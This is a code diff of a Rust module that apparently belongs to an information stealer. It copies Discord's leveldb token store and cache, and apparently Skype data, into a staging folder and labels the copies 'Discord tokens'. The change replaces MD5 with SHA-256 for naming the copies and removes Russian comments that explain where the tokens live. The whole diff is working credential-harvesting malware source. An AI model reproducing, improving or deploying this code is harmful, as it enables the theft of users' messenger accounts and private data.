@@ -1,6 +1,6 @@
 use std::fs;
 use std::path::{Path, PathBuf};
-use md5::{Md5, Digest};
+use sha2::{Sha256, Digest};
 
 pub fn collect(base: &PathBuf) -> String {
     let mut out = String::new();
@@ -18,7 +18,7 @@ pub fn collect(base: &PathBuf) -> String {
 }
 
 fn unique_suffix(p: &Path) -> String {
-    let mut h = Md5::new();
+    let mut h = Sha256::new();
     h.update(p.to_string_lossy().as_bytes());
     format!("{:x}", h.finalize())[..8].to_string()
 }
@@ -111,7 +111,6 @@ fn skype(base: &PathBuf) -> String {
 fn discord(base: &PathBuf) -> String {
     let mut out = String::new();
     let roaming = dirs::data_dir().unwrap_or_default();
-    // Discord токены в leveldb: %APPDATA%\discord\Local Storage\leveldb
     let p = roaming.join("discord").join("Local Storage").join("leveldb");
     if p.exists() {
         let dest = base.join(format!("discord_ldb_{}", unique_suffix(&p)));
@@ -119,7 +118,6 @@ fn discord(base: &PathBuf) -> String {
             out.push_str(&format!("\n[messenger] Discord tokens -> {}", dest.display()));
         }
     }
-    // также кэш
     let p2 = roaming.join("discord").join("Cache");
     if p2.exists() {
         let dest = base.join(format!("discord_cache_{}", unique_suffix(&p2)));
